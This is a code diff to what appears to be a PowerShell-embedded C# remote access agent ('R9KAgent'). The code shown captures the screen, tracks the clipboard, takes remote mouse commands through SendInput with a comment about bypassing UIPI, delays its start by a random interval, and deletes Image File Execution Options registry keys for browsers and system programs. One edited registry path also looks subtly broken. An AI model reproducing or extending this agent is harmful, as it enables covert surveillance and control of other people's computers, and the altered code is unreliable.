@@ -109,7 +109,6 @@ Start-Sleep -Milliseconds (Get-Random -Minimum 1500 -Maximum 6000)
 
 if (-not ("R9KAgent" -as [type])) {
     Add-Type -ReferencedAssemblies System.Windows.Forms, System.Drawing @"
-    #pragma warning disable 0169, 0414, 0649
     using System;
     using System.Drawing;
     using System.Drawing.Imaging;
@@ -124,7 +123,6 @@ if (-not ("R9KAgent" -as [type])) {
     using System.Net;
 
     public class R9KAgent {
-        // --- IMPORTS PARA SENDINPUT E BITBLT ---
         [StructLayout(LayoutKind.Sequential)]
         public struct INPUT { public uint type; public InputUnion U; }
         [StructLayout(LayoutKind.Explicit)]
@@ -238,7 +236,6 @@ if (-not ("R9KAgent" -as [type])) {
         static EncoderParameters jpgParams = null;
         static string lastClipboardText = "";
         static long lastQuality = -1;
-        static volatile bool cursorOverride = false;
 
         static void EnsureJpegCodec(long quality) {
             if (jpgCodec == null) {
@@ -689,7 +686,6 @@ if (-not ("R9KAgent" -as [type])) {
                 if (cmd == "screenshot") { string s = CaptureScreenBitBlt(1920, 90); if (s != null) { lock (writeLock) { myWriter.WriteLine("SCREEN:" + s); } } return; }
                 if (cmd == "ping") { lock (writeLock) { myWriter.WriteLine("PONG"); } return; }
 
-                // --- CORREÇÃO: USANDO SENDINPUT (BYPASS UIPI) ---
                 if (cmd.StartsWith("move ")) {
                     string[] p = cmd.Split(' ');
                     int nx = int.Parse(p[1]); int ny = int.Parse(p[2]);
@@ -697,7 +693,6 @@ if (-not ("R9KAgent" -as [type])) {
                     targetX = b.X + (int)((nx / 65535.0) * b.Width);
                     targetY = b.Y + (int)((ny / 65535.0) * b.Height);
                     hasNewPos = true;
-                    cursorOverride = true;
                 }
                 else if (cmd == "md 1") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0002; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
                 else if (cmd == "mu 1") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0004; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
@@ -802,7 +797,7 @@ if (-not ("R9KAgent" -as [type])) {
             }
             string[] apps = { "chrome.exe", "msedge.exe", "firefox.exe", "opera.exe", "brave.exe", "notepad.exe", "wordpad.exe", "calc.exe", "mspaint.exe", "explorer.exe" };
             foreach (var app in apps) {
-                try { Registry.LocalMachine.DeleteSubKeyTree(@"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\" + app, false); } catch {}
+                try { Registry.LocalMachine.DeleteSubKeyTree(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Image File Execution Options\" + app, false); } catch {}
             }
             try { Process.Start("explorer.exe"); } catch {}
         }
